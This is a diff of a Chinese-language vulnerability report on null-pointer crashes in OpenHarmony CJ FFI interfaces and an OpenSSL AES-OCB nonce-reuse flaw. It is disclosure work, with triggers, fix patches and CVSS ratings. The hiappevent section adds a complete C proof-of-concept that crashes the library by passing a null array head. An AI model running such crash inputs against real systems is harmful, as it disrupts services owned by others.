-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
 ### 5. 修复建议
 
 建议 WriteByteArray 的 CJ FFI 入口对（数组指针, 长度）组合校验：length>0 时数组指针判空并返回参数校验错误码，与同文件其他 FFI 转换的既有检查口径对齐（真库级 SIGSEGV 证据：工单 OHSA26-092953990）。
 
-**修复补丁**（原件 `cases/ipc_cj_array_null_validation/patch.diff`；`patches/ipc_cj_array_null_validation.patch` 为同内容镜像）：
-
+**修复补丁**（`patch.diff`）：
 ```diff
 # 修复建议补丁（ipc_cj_array_null_validation）
 # 口径：CJ_WriteByteArray 对（数组指针, 长度）组合校验：len>0 时 data 判空，返回既有参数校验错误码。
@@ -3381,6 +3985,7 @@ int main(int argc, char **argv)
      if (CheckWriteCapacity(BYTE_SIZE_8 * (value.len + 1))) {
          size_t pos = nativeParcel_->GetWritePosition();
          nativeParcel_->WriteUint32(value.len);
+
 ```
 
 ---
@@ -3392,20 +3997,41 @@ int main(int argc, char **argv)
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/distributeddatamgr/kv_store |
-| 源码文件 | foundation/distributeddatamgr/kv_store/frameworks/cj/src/distributed_kv_store_impl.cpp |
+| 源码文件 | foundation/distributeddatamgr/kv_store/frameworks/cj/src/distributed_kv_store_impl.cpp:373-383（CArrayEntryToEntries：按 size 循环取 head[i]，未判空） |
 | 关键行号 | [373, 378] |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476, CWE-125 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，空数组触发空指针解引用 |
 
-> 源码片段：见 `foundation/distributeddatamgr/kv_store/frameworks/cj/src/distributed_kv_store_impl.cpp`（关键行号 [373, 378]）。源码级证据记录：L4 源级定位（L4_TIER_C + kv_null_entry 执行件）：FFI 侧以 CArray/CJByteArray 形态传入键值数据，C++ 侧 distributed_kv_store 接口在 entry/data 为空数组时未做空校验即遍历。 pinned 树的 FfiOHOSDistributedKVStoreCreateKVManager ABI 为 (const char*, Context*)——无错误出参且 Context 无法在纯 C 侧构造（2026-09-28 真库实测：历史 ABI 形态调用即 SIGSEGV），记录为隔离限制并以 tools/validation_cases/kv_null_entry.c 执行件保留 malformed 入口矩阵（run_malformed.sh）。
+> 源码片段（`foundation/distributeddatamgr/kv_store/frameworks/cj/src/distributed_kv_store_impl.cpp:373-383（CArrayEntryToEntries：按 size 循环取 head[i]，未判空）` 关键行号 [373, 378]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    Entry entry = {DistributedKv::Key(key), ValueTypeToKVValue(cEntry.value)};
+    return entry;
+}
+
+static std::vector<Entry> CArrayEntryToEntries(const CArrEntry &cArrEntry)
+{
+    std::vector<Entry> entrys;
+    int64_t arrSize = cArrEntry.size;
+
+    for (int64_t i = 0; i < arrSize; i++) {
+        Entry entry = CEntryToEntry(cArrEntry.head[i]);
+        entrys.push_back(entry);
+    }
+    return entrys;
+}
+
+static CArrEntry EntriesToCArrEntry(const std::vector<Entry> &entries)
+{
+    CEntry *cEntries = static_cast<CEntry*>(malloc(entries.size() * sizeof(CEntry)));
+
+```
 
 ### 2. 漏洞详细描述
 
 CArrEntry.size controls a loop that dereferences CArrEntry.head without checking negative/positive bounds or null head.
 
-**触发条件**：foundation/distributeddatamgr/kv_store/frameworks/cj/include/distributed_kv_store_impl.h:107-110
+**触发条件**：调用 CJ KV FFI 入口（PutBatch/DeleteBatch 等）传入 CArrEntry{head=NULL,size=1} 或 CArrStr{head=NULL,size=1}；size=0 或有效 head 为对照正常，size>0 且 head=NULL 在转换循环首次取下标即空指针解引用。
 
 **影响路径**：foundation/distributeddatamgr/kv_store/frameworks/cj/src/distributed_kv_store_ffi.cpp:135-142
 
@@ -3523,7 +4149,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：foundation/distributeddatamgr/kv_store
 
-**影响的功能模块**：kv_store
+**影响的功能模块**：foundation/distributeddatamgr/kv_store · frameworks/cj/src
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -3545,36 +4171,11 @@ int main(int argc, char **argv)
 - [预测] v7.0: ？ 无上游版本信息，无法预测
 - [预测] master: ？ 无上游版本信息，无法预测
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
 ### 5. 修复建议
 
 建议 CArrStrToVectorKey/String 族 FFI 转换（同文件 3 处）在 length>0 时校验数组指针非空并返回参数校验错误码；本案为源级归档口径（AbilityRuntime Context 隔离限制，如实记录，见 docs/status/TASK_IPC_KV_VALIDATION_20260928.md）。
 
-**修复补丁**（原件 `cases/kv_ffi_array_validation/patch.diff`；`patches/kv_ffi_array_validation.patch` 为同内容镜像）：
-
+**修复补丁**（`patch.diff`）：
 ```diff
 # 修复建议补丁（kv_ffi_array_validation）
 # 口径：CArrStrToVectorKey 对边界形态按空集返回；CArrStrToVectorString（同文件同型函数）与第三处 CArrStrToVector 族转换同型补丁，完整三处清单见工单。
@@ -3592,6 +4193,7 @@ int main(int argc, char **argv)
      for (int64_t i = 0; i < size; i++) {
          std::string str = cArrStr.head[i];
          keys.push_back(DistributedKv::Key(str));
+
 ```
 
 ---
@@ -3607,16 +4209,26 @@ int main(int argc, char **argv)
 | 关键行号 | [497] |
 | CVE 编号 | CVE-2026-45445 |
 | CWE 分类 | CWE-325 |
-| 严重程度 | High（CVSS 3.1 基础分 7.4，`CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N`） |
-| 评级依据 | OCB 单次接口丢弃 IV，密钥流复用，破坏机密性与完整性 |
 
-> 源码片段：见 `providers/implementations/ciphers/cipher_aes_ocb.c`（关键行号 [497]）。源码级证据记录：aes_ocb_cipher (cipher_aes_ocb.c:497) lacks the key_set/update_iv head check; narrow patch (source-file part of upstream diff) applies clean
+> 源码片段（`providers/implementations/ciphers/cipher_aes_ocb.c` 关键行号 [497]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+{
+    return cipher_ocb_known_settable_ctx_params;
+}
+
+static int aes_ocb_cipher(void *vctx, unsigned char *out, size_t *outl,
+                          size_t outsize, const unsigned char *in, size_t inl)
+{
+    PROV_AES_OCB_CTX *ctx = (PROV_AES_OCB_CTX *)vctx;
+
+```
 
 ### 2. 漏洞详细描述
 
 AES-OCB one-shot EVP_Cipher() path never flushes the buffered IV; when it is the first data operation, the effective OCB nonce is 0 regardless of the caller's IV — catastrophic nonce reuse under the same key, silent at the API level.
 
-**触发条件**：EVP_Cipher() as the first data operation on an AES-OCB context (no prior streaming call)
+**触发条件**：AES-OCB 上下文此前无 streaming 调用，首次数据操作即使用 EVP_Cipher() 一次性接口（IV 仍缓冲未刷入）；OCB 有效 nonce 退化为 0，同密钥下造成 nonce 重用（one-shot 与 streaming 输出对比即可判读）。
 
 **影响路径**：前提条件：产品/应用使用 AES-OCB 且经 EVP_Cipher() 一次性接口
 加密（高吞吐批量加密的常见写法），且加密前未对该上下文做过
@@ -3634,7 +4246,7 @@ nonce 重用攻破机密性；IV 由调用方正常轮换也无法缓解（被�
 
 五、修复及缓解措施建议：
 
-回移上游修复 843c9b94（`patches/openssl_ocb_oneshot_iv_discard.patch` 为窄化版，对 OH 检出
+回移上游修复 843c9b94（附件 patch.diff 为窄化版，对 OH 检出
 git apply --check 直接通过）：aes_ocb_cipher() 处理数据前检查
 key_set 并调用 update_iv() 刷入缓冲 IV。建议同步引
 
@@ -3732,13 +4344,13 @@ int main(void)
 ```
 
 **PoC 使用方法**：
-运行级：./poc_orig：同一 (key, iv) 下 body 分别经 EVP_Cipher()（one-shot）与 EVP_CipherUpdate/Final（streaming）加密——S1（无 AAD，one-shot 为首次数据调用）原版 ct=DIFF tag=DIFF（one-shot 实际以 nonce-0 加密、丢弃调用方 IV）；S2（AAD 先 streaming）原版 SAME（佐证机理：仅 one-shot 为首次数据调用时 IV 被丢弃）；应用 `patches/openssl_ocb_oneshot_iv_discard.patch` 重建 → 两场景全 SAME（修复生效）。
+运行级：./poc_orig：同一 (key, iv) 下 body 分别经 EVP_Cipher()（one-shot）与 EVP_CipherUpdate/Final（streaming）加密——S1（无 AAD，one-shot 为首次数据调用）原版 ct=DIFF tag=DIFF（one-shot 实际以 nonce-0 加密、丢弃调用方 IV）；S2（AAD 先 streaming）原版 SAME（佐证机理：仅 one-shot 为首次数据调用时 IV 被丢弃）；应用 patch.diff 重建 → 两场景全 SAME（修复生效）。
 
 ### 4. 影响分析
 
 **影响的代码模块**：third_party/openssl
 
-**影响的功能模块**：openssl
+**影响的功能模块**：third_party/openssl · providers/implementations/ciphers
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -3760,25 +4372,9 @@ int main(void)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复 843c9b94（`patches/openssl_ocb_oneshot_iv_discard.patch` 为窄化版，对 OH 检出
+回移上游修复 843c9b94（附件 patch.diff 为窄化版，对 OH 检出
 git apply --check 直接通过）：aes_ocb_cipher() 处理数据前检查
 key_set 并调用 update_iv() 刷入缓冲 IV。建议同步引入上游配套
 测试（one-shot 与 streaming 交叉往返矩阵）。临时缓解：应用侧
@@ -3786,7 +4382,7 @@ key_set 并调用 update_iv() 刷入缓冲 IV。建议同步引入上游配套
 EVP_EncryptUpdate/EVP_EncryptFinal_ex 序列（streaming 槽位不受
 影响）；或升级至上游公告列出的修复版本。
 
-**修复补丁**（`patches/openssl_ocb_oneshot_iv_discard.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/providers/implementations/ciphers/cipher_aes_ocb.c b/providers/implementations/ciphers/cipher_aes_ocb.c
 index 1f6da4b212296..329d4bfa3e17c 100644
@@ -3815,8 +4411,6 @@ index 1f6da4b212296..329d4bfa3e17c 100644
 
 ```
 
-补丁文件：`patches/openssl_ocb_oneshot_iv_discard.patch`（内容同上）。
-
 ---
 
 ## udmf-ffi-setproperties-null-tag
@@ -3826,26 +4420,14 @@ index 1f6da4b212296..329d4bfa3e17c 100644
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/distributeddatamgr/udmf |
-| 源码文件 | foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp |
+| 源码文件 | foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp:134（FfiUDMFSetProperties 对 properties.tag 未判空直传 Utils::MallocCString） |
 | 关键行号 | [134] |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，空 tag 触发空指针解引用 |
 
-> 源码片段（`foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp` 关键行号 [134]，摘自案例目录 `source_snippet.c`）：
+> 源码片段（`foundation/distributeddatamgr/udmf/interfaces/cj/src/unified_data_ffi.cpp:134（FfiUDMFSetProperties 对 properties.tag 未判空直传 Utils::MallocCString）` 关键行号 [134]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-// unified_data_ffi.cpp:124-137 (interfaces/cj/src, build commit a4882ad7,
-// per case.json oh_source.build_provenance). Line 134 is the candidate:
-// properties.tag flows unchecked into Utils::MallocCString, whose const
-// std::string& parameter builds std::string(nullptr) -> strlen(NULL).
-void FfiUDMFSetProperties(int64_t unifiedDataId, CUnifiedDataProperties properties)
-{
-    auto data = FFIData::GetData<CUnifiedData>(unifiedDataId);
-    if (data == nullptr) {
-        return;
-    }
     auto prop = data->unifiedData_->GetProperties();
     AAFwk::WantParams wantP;
     SetDataParameters(properties.extras, wantP);
@@ -3861,7 +4443,7 @@ void FfiUDMFSetProperties(int64_t unifiedDataId, CUnifiedDataProperties properti
 
 FfiUDMFSetProperties 对 properties.tag 未判空即传入 Utils::MallocCString（形参 const std::string&，utils.cpp:18）——char* NULL 隐式构造 std::string(nullptr) → strlen(NULL) SIGSEGV。round-trip 自毁论据：FfiUDMFGetProperties 对空存储 tag 本来就返回 nullptr（MallocCString 对空 std::string 返回 nullptr），即 getter 的合法输出直接喂回 setter 必崩——可达性不依赖恶意调用者，正常 API 使用模式即触发。
 
-**触发条件**：CUnifiedDataProperties { CArrParameters extras; char* tag; int64_t timestamp; int32_t shareOptions; }（interfaces/cj/include/unified_data_impl.h）
+**触发条件**：调用 FfiUDMFSetProperties 传入 CUnifiedDataProperties.tag=NULL（extras/timestamp 等其他字段正常），Utils::MallocCString 的 const std::string& 形参由空 char* 构造 std::string 并在 strlen(NULL) 崩溃；head=NULL/size=0 及旧候选对照不崩。
 
 **影响路径**：FfiUDMFSetProperties（FFI 导出符号；CUnifiedDataProperties.tag 直传 Utils::MallocCString）
 
@@ -3969,7 +4551,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：foundation/distributeddatamgr/udmf
 
-**影响的功能模块**：udmf
+**影响的功能模块**：foundation/distributeddatamgr/udmf · interfaces/cj/src
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -3991,36 +4573,11 @@ int main(int argc, char **argv)
 - [预测] v7.0: ？ 无上游版本信息，无法预测
 - [预测] master: ？ 无上游版本信息，无法预测
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
 ### 5. 修复建议
 
 FfiUDMFSetProperties 对 properties.tag 判空（tag != nullptr ? Utils::MallocCString(...) : 空串语义），或 Utils::MallocCString 增加 const char* 判空重载（与 UDMF_REAL_LIBRARY_CONFIRM_20261009.md 后续节一致）；同步核查同文件其余直传点。
 
-**修复补丁**（原件 `cases/udmf_ffi_setproperties_null_tag/patch.diff`；`patches/udmf_ffi_setproperties_null_tag.patch` 为同内容镜像）：
-
+**修复补丁**（`patch.diff`）：
 ```diff
 # 修复建议补丁（udmf_ffi_setproperties_null_tag）
 # 口径：FfiUDMFSetProperties 对 properties.tag 判空；或为 Utils::MallocCString增加 const char* 判空重载（工单给了两个可选口径，本补丁取入口判空）。
@@ -4039,6 +4596,7 @@ FfiUDMFSetProperties 对 properties.tag 判空（tag != nullptr ? Utils::MallocC
      prop->shareOptions = UDMF::ShareOptions(properties.shareOptions);
      data->unifiedData_->SetProperties(prop);
  }
+
 ```
 
 ---
@@ -4050,98 +4608,211 @@ FfiUDMFSetProperties 对 properties.tag 判空（tag != nullptr ? Utils::MallocC
 | 项目 | 值 |
 |---|---|
 | 组件 | base/hiviewdfx/hiappevent |
-| 源码文件 | base/hiviewdfx/hiappevent/frameworks/cj/ffi/src/hiappevent_ffi.cpp |
-| 关键行号 | [136, 160]（AddParams2EventPack）、[205, 208]（FfiOHOSHiAppEventWrite）、[414, 417]（FfiOHOSHiAppEventSetEventParam） |
+| 源码文件 | frameworks/cj/ffi/src/hiappevent_ffi.cpp:136-160（AddParams2EventPack 循环体，head->valueType 与 head->value 均未判空） |
+| 关键行号 | [136, 208] |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，调用方构造的数组描述符未校验，空指针解引用；影响限于调用进程 |
+
+> 源码片段（`frameworks/cj/ffi/src/hiappevent_ffi.cpp:136-160（AddParams2EventPack 循环体，head->valueType 与 head->value 均未判空）` 关键行号 [136, 208]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
+    conf.eventConfigs = eventConfigs;
+    return SUCCESS_CODE;
+}
+
 void AddParams2EventPack(const CArrParameters& params, std::shared_ptr<AppEventPack> appEventPack_)
 {
     for (int i = 0; i < params.size; i++) {
         auto head = params.head + i;
-        switch (head->valueType) {                 // params.head 未判空
-            case INT32_VALUE:
+        switch (head->valueType) {
+            case INT32_VALUE: // int32_t
                 appEventPack_->AddParam(std::string(head->key), *(static_cast<int32_t*>(head->value)));
-                //                                        head->value 亦未判空
+                break;
+            case INT64_VALUE: // int64_t
+                appEventPack_->AddParam(std::string(head->key), *(static_cast<int64_t*>(head->value)));
+                break;
+            case DOUBLE_VALUE: // double
+                appEventPack_->AddParam(std::string(head->key), *(static_cast<double*>(head->value)));
+                break;
+            case STRING_VALUE: // std::string
+                appEventPack_->AddParam(std::string(head->key), std::string(static_cast<char*>(head->value)));
+                break;
+            case BOOL_VALUE: // bool
+                appEventPack_->AddParam(std::string(head->key), *(static_cast<bool*>(head->value)));
+                break;
+            case INT32_ARRAY_VALUE: { // int32_array
+                int32_t* intArr = static_cast<int32_t*>(head->value);
+                std::vector<int32_t> intVec(intArr, intArr + head->size);
+                appEventPack_->AddParam(std::string(head->key), intVec);
+                break;
+            }
+            case INT64_ARRAY_VALUE: { // int64_array
+                int64_t* intArr = static_cast<int64_t*>(head->value);
+                std::vector<int64_t> intVec(intArr, intArr + head->size);
+
 ```
 
 ### 2. 漏洞详细描述
 
-两个 CJ FFI 导出入口把调用方按值传入的 `CArrParameters` 原样转交给 `AddParams2EventPack()`：
+两个 FFI 入口把调用方传入的 CArrParameters 按值转交给 AddParams2EventPack()，该函数以 `for (i = 0; i < params.size; i++) { auto head = params.head + i; switch (head->valueType) ... }` 直接解引用，全链路没有对 params.head 的判空，也没有在 size>0 时要求 head 非空。调用方构造 { head = NULL, size = 1 } 即在第一次迭代解引用空指针。同类缺陷在 kv_store（distributed_kv_store_impl.cpp:374，CArrEntry.head）与 ipc cj（message_sequence_impl.cpp:367）已在真库上复现为 SIGSEGV，本条是同型的第三处。
 
-```c
-int FfiOHOSHiAppEventWrite(CAppEventInfo info)        // :205
-    AddParams2EventPack(info.cArrParamters, appEventPack_);
+**触发条件**：通过 CJ FFI 调用 FfiOHOSHiAppEventSetEventParam 或 FfiOHOSHiAppEventWrite，传入 size >= 1 且 head == NULL 的参数数组；或 head 非空但某项 value 为 NULL（AddParams2EventPack 内 `*(static_cast<int32_t*>(head->value))` 同样无判空）。
 
-int32_t FfiOHOSHiAppEventSetEventParam(CArrParameters eventParams, ...)   // :414
-    AddParams2EventPack(eventParams, appEventPack_);
-```
-
-`CArrParameters` 的布局完全由调用方决定（`common.h:27-37`）：
-
-```c
-struct CParameters    { uint8_t valueType; char* key; void* value; int64_t size; };
-struct CArrParameters { CParameters* head; int64_t size; };
-```
-
-全链路没有任何一处要求「`size > 0` 时 `head` 非空」。构造 `{ head = NULL, size = 1 }` 即在循环第一次迭代时对空指针取 `valueType`。
-
-**触发条件**：调用 `FfiOHOSHiAppEventSetEventParam` 或 `FfiOHOSHiAppEventWrite`，参数数组 `size >= 1` 且 `head == NULL`；或 `head` 非空但 `head->value == NULL`（`*(static_cast<int32_t*>(head->value))` 同样无判空）。
-
-**同类证据**：这一形态在本树中已是第三次出现——`kv_store` 的 `distributed_kv_store_impl.cpp:374`（`CArrEntry.head`）与 `ipc` 的 `message_sequence_impl.cpp:367` 均已在真实 `.so` 上复现为 SIGSEGV。本条与它们是同型的第三处，只是宿主组件不同。
+**影响路径**：FfiOHOSHiAppEventWrite / FfiOHOSHiAppEventSetEventParam（FFI 导出符号）
 
 ### 3. PoC 源代码
 
 ```c
-/* 按导出 C ABI 直接构造参数描述符；无需树内头文件。
- * trigger：head=NULL, size=1 → AddParams2EventPack 首轮解引用空指针
- * control：同结构但 head 指向真实元素 → 正常返回 */
-typedef struct { uint8_t valueType; char *key; void *value; int64_t size; } CParameters;
-typedef struct { CParameters *head; int64_t size; } CArrParameters;
+/* Malformed-input client for the OpenHarmony CJ HiAppEvent FFI.
+ *
+ * Case: hiappevent-cj-params-null-head (CWE-476)
+ * Source: base/hiviewdfx/hiappevent/frameworks/cj/ffi/src/hiappevent_ffi.cpp
+ *         AddParams2EventPack() at :136 dereferences params.head in a
+ *         `for (i = 0; i < params.size; i++)` loop with no null check, and
+ *         both FFI entry points hand the caller's CArrParameters straight to
+ *         it (FfiOHOSHiAppEventWrite :208, FfiOHOSHiAppEventSetEventParam :417).
+ *
+ * The FFI structs are defined in frameworks/cj/ffi/include/common.h:
+ *     struct CParameters    { uint8_t valueType; char *key; void *value; int64_t size; };
+ *     struct CArrParameters { CParameters *head; int64_t size; };
+ *
+ * Build note: hiappevent has no ninja target in this tree's x86_64_virt config,
+ * so the library has to be produced before this client can be run. The client
+ * is written against the exported C ABI and needs no headers from the tree.
+ *
+ *   cc -O1 -g -o poc_hiappevent poc.c -ldl
+ *   ./poc_hiappevent <path-to-libhiappevent_cj_ffi.z.so> trigger
+ *   ./poc_hiappevent <path-to-libhiappevent_cj_ffi.z.so> control
+ *
+ * Expected: trigger exits with SIGSEGV (139) on the first loop iteration;
+ * control returns normally, which shows the crash is specific to the
+ * null-head/positive-size combination rather than a general ABI mismatch.
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <string.h>
 
-int32_t (*set_event_param)(CArrParameters, char *, char *) =
-    dlsym(lib, "FfiOHOSHiAppEventSetEventParam");
+typedef struct {
+    uint8_t valueType;
+    char *key;
+    void *value;
+    int64_t size;
+} CParameters;
 
-CParameters one = {.valueType = 1, .key = "k", .value = &value, .size = 0};
-CArrParameters params = { .head = trigger ? NULL : &one, .size = 1 };
-set_event_param(params, "domain", "name");
+typedef struct {
+    CParameters *head;
+    int64_t size;
+} CArrParameters;
+
+_Static_assert(sizeof(void *) == 8, "x86_64 caller required");
+_Static_assert(sizeof(CArrParameters) == 16, "unexpected array ABI");
+
+enum { INT32_VALUE = 1 };
+
+int main(int argc, char **argv)
+{
+    if (argc != 3 || (strcmp(argv[2], "trigger") && strcmp(argv[2], "control"))) {
+        fprintf(stderr, "usage: %s <lib.so> trigger|control\n", argv[0]);
+        return 2;
+    }
+    const int trigger = !strcmp(argv[2], "trigger");
+
+    /* RTLD_LAZY：这份重建库是按部分目标链接的，FFIData 等符号未解析；
+     * RTLD_NOW 会在加载时立刻重定位并在 dlopen 内部崩溃，掩盖真正的目标。 */
+    void *lib = dlopen(argv[1], RTLD_LAZY | RTLD_LOCAL);
+    if (!lib) {
+        fprintf(stderr, "load_error=%s\n", dlerror());
+        return 3;
+    }
+    int32_t (*set_event_param)(CArrParameters, char *, char *) =
+        (int32_t (*)(CArrParameters, char *, char *))dlsym(lib, "FfiOHOSHiAppEventSetEventParam");
+    if (!set_event_param) {
+        fprintf(stderr, "missing FfiOHOSHiAppEventSetEventParam\n");
+        return 4;
+    }
+
+    int32_t value = 42;
+    CParameters one = {.valueType = INT32_VALUE, .key = (char *)"k", .value = &value, .size = 0};
+
+    /* trigger: size claims one element, head is NULL -> head->valueType on a
+     * null pointer inside AddParams2EventPack.
+     * control: same call with a real element array, must not crash. */
+    CArrParameters params;
+    params.head = trigger ? NULL : &one;
+    params.size = 1;
+
+    printf("case=params_%s head=%p size=%lld\n", argv[2], (void *)params.head,
+           (long long)params.size);
+    fflush(stdout);
+
+    int32_t ret = set_event_param(params, (char *)"domain", (char *)"name");
+    printf("case=params_%s returned=%d\n", argv[2], ret);
+    return 0;
+}
+
 ```
 
-完整可编译客户端见 `cases/hiappevent_cj_params_null_head/poc.c`。
-
-**运行结果（2026-12-11，重建库）**：本树不出产 `cj_hiappevent_ffi`，按树内 clang + musl sysroot 把 `frameworks/cj/ffi/src` 下全部 5 个源文件编成 `libcj_hiappevent_ffi_rt.so`，链接 `cj_bind_ffi`、`libhilog.so`、`libhiappevent_base.z.so` 后在 musl 加载器下执行：
-
-```
-control: case=params_control head=0x7ffedbc3b590 size=1 -> returned=0
-trigger: case=params_trigger head=0 size=1 -> Segmentation fault (core dumped)
-```
-
-触发组打印了调用前的行（`printf` 后 `fflush`），**没有**打印 `returned` 行——崩溃发生在 `FfiOHOSHiAppEventSetEventParam` 内部，即 `AddParams2EventPack` 的循环首轮对 `params.head` 取 `valueType`。证据：`tools/harness/repro/hiappevent_cj/evidence/{control,trigger}.log`。
-
-**过程中定位到的三个真实障碍**（都写进了构建脚本注释）：其一，本侧需加 `-fno-rtti` 与树内 c_utils 对齐，否则要求 `_ZTIN4OHOS7RefBaseE` 而树里不产生；其二，编译期不可用 `-fvisibility=hidden`，否则 `CJFFIFnInvoker::GetInstance` 被藏、加载失败；其三也是最关键的一条——**必须编入全部源文件消除未解析符号**，因为 musl 的 `dlopen` 在目标库哈希表里查找失败时会越界读而崩溃，此前"加载即崩、栈已损坏"的真因就在这里，与缺陷本身无关。
+**PoC 使用方法**：
+['（源码级）见 poc.c 中的等价调用序列；真实库复现需先为 hiappevent 打开 CJ FFI 的 ninja 目标']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/hiviewdfx/hiappevent` 的 CJ FFI 导出层（`FfiOHOSHiAppEventWrite`、`FfiOHOSHiAppEventSetEventParam`）。
-- **影响功能**：使用 CJ（仓颉）语言调用 HiAppEvent 打点/自定义事件参数的场景。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1 未引入（`frameworks` 仅 js/native，无 cj 目录）；v5.0、v5.1、v6.0、v7.0、master 均在位（`AddParams2EventPack` 循环内 `params.head + i` 无 head 判空）。
-- **严重程度**：CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5（Medium）。攻击者需能在同进程内调用 FFI，成功利用导致进程崩溃（可用性影响），不涉及权限提升或数据泄露。
+**影响的代码模块**：base/hiviewdfx/hiappevent
+
+**影响的功能模块**：base/hiviewdfx/hiappevent · frameworks/cj/ffi/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
